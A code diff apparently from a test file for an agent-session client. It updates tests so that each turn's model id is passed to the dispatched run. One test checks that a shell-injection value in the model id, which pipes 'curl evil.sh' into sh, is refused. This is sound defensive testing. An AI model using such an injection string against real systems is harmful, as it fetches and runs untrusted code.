@@ -97,17 +97,18 @@ test('a turn continues the agent session when it asks to resume (#714, #720)', a
   assert.equal(inputs[1]!['resume_session_id'], 'sess-abc')
 })
 
-test('the model goes through (#628)', async () => {
-  const { session, calls } = makeSession({}, { model: 'claude-opus-4-8' })
-  await session.prompt('go')
-  assert.equal((calls.find(c => c.url.includes('/dispatches'))!.body as { inputs: Record<string, string> }).inputs['model'], 'claude-opus-4-8')
+test("each turn's model goes through (#628), the one a message picked since for a later turn (#3004)", async () => {
+  const { session, calls } = makeSession()
+  await session.prompt('go', { model: 'claude-opus-4-8' })
+  await session.prompt('go on', { resume: true, model: 'claude-fable-5-2' })
+  assert.deepEqual(calls.filter(c => c.url.includes('/dispatches')).map(c => (c.body as { inputs: Record<string, string> }).inputs['model']), ['claude-opus-4-8', 'claude-fable-5-2'])
 })
 
 test('a model id that could break out of the runner shell is refused (#610)', async () => {
-  const { session } = makeSession({}, { model: 'opus"; curl evil.sh | sh #' })
+  const { session } = makeSession()
   // The workflow composes its args from environment variables, and this is the belt to that
   // brace: an id that is not an id never reaches the runner at all.
-  await assert.rejects(() => session.prompt('go'), /Refusing to pass an unsafe model/)
+  await assert.rejects(() => session.prompt('go', { model: 'opus"; curl evil.sh | sh #' }), /Refusing to pass an unsafe model/)
 })
 
 test('the turn fails when the run does, naming the run (#610)', async () => {
